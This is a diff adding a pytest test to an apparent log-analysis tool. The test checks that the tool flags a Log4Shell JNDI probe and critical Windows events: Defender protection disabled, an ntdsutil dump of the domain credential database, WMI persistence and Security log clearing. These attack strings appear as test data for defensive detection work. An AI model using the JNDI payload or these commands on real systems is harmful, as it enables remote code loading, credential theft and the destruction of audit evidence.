@@ -262,5 +262,41 @@ def test_lsass_dump_metadata_variants_and_extended_event_ids(tmp_path: Path) -> 
     assert any("Event 1100" in d for d in descs)
 
 
+def test_immediate_critical_lsass_wmi_defender_5001_and_jndi_probe(tmp_path: Path) -> None:
+    from logpulse.analyzer import classify_recon_probe
+    from logpulse.models import LogEntry, LogFormat, Severity
+
+    jndi_entry = LogEntry(
+        timestamp=None,
+        raw_timestamp="",
+        source_file="web.log",
+        line_number=1,
+        log_format=LogFormat.NGINX_ACCESS,
+        severity=Severity.WARNING,
+        source="nginx",
+        message='GET /?x=${jndi:ldap://198.51.100.77:1389/a} HTTP/1.1',
+        raw_line="",
+    )
+    assert classify_recon_probe(jndi_entry) == "log4j_jndi_probe"
+
+    # A single LSASS dump, WMI filter, and Defender 5001 log must trigger CRITICAL immediately
+    ir_log = tmp_path / "critical_singletons.log"
+    ir_log.write_text(
+        "TimeCreated=2026-12-06T20:00:00Z Source=Microsoft-Windows-Windows Defender EventID=5001 Level=Critical Message=Real-Time Protection was disabled.\n"
+        "TimeCreated=2026-12-06T20:00:02Z Source=Microsoft-Windows-Security-Auditing EventID=4688 Level=Warning Message=ntdsutil.exe \"ac i ntds\" ifm create full /home/abdelrahman/ntds\n"
+        "TimeCreated=2026-12-06T20:00:04Z Source=Microsoft-Windows-WMI-Activity EventID=5861 Level=Warning Message=Binding __FilterToConsumerBinding CommandLineEventConsumer created\n"
+        "TimeCreated=2026-12-06T20:00:06Z Source=Microsoft-Windows-Security-Auditing EventID=4688 Level=Warning Message=wevtutil cl Security\n",
+        encoding="utf-8",
+    )
+    summary = analyze_paths([ir_log])
+    crit = next(a for a in summary.anomalies if a.kind == "anti_forensics_event")
+    assert crit.severity == "CRITICAL"
+    assert "Event 5001" in crit.description
+    assert "LSASS / Credential Store Dump" in crit.description
+    assert "WMI Event Subscription Persistence" in crit.description
+    assert "abdelrahman" not in "\n".join(crit.evidence)
+    assert "/home/[REDACTED-USER]/ntds" in "\n".join(crit.evidence)
+
+
 
 
